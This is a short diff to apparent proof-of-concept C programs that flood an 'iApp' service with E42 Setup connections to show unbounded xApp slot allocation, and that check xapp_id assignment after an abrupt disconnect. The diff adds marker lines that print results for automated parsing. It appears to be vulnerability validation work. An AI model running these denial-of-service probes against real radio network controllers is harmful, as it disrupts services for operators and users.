@@ -921,6 +921,7 @@ int main(void)
     int i, connected = 0;
 
     setbuf(stdout, NULL);
+    printf("@@DOS_REQUESTED=%d@@\\n", NUM_CONNECTIONS);
     printf("[poc] Unbounded Allocation via rapid E42 Setup\\n");
     printf("[poc] Opening %d connections to iApp on port %d...\\n",
            NUM_CONNECTIONS, TARGET_PORT);
@@ -951,6 +952,7 @@ int main(void)
             printf("[poc] Registered %d xApps...\\n", connected);
     }
 
+    printf("@@DOS_CONNECTED=%d@@\\n", connected);
     if (connected >= 5) {
         printf("[poc] CONFIRMED: %d xApp slots allocated without rate limit or cap.\\n", connected);
     } else {
@@ -1119,6 +1121,7 @@ int main(void)
     if (send_e42_setup(fd1) < 0) { close(fd1); return 1; }
     usleep(2000000);
     long xid1 = recv_xapp_id(fd1);
+    printf("@@XAPP_ID_1=%ld@@\\n", xid1);
     printf("[poc] Session 1: assigned xapp_id = %ld\\n", xid1);
 
     /* Abrupt disconnect (no graceful shutdown) */
@@ -1136,6 +1139,7 @@ int main(void)
     if (send_e42_setup(fd2) < 0) { close(fd2); return 1; }
     usleep(2000000);
     long xid2 = recv_xapp_id(fd2);
+    printf("@@XAPP_ID_2=%ld@@\\n", xid2);
     printf("[poc] Session 2: assigned xapp_id = %ld\\n", xid2);
 
     if (xid1 >= 0 && xid2 >= 0 && xid2 > xid1) {
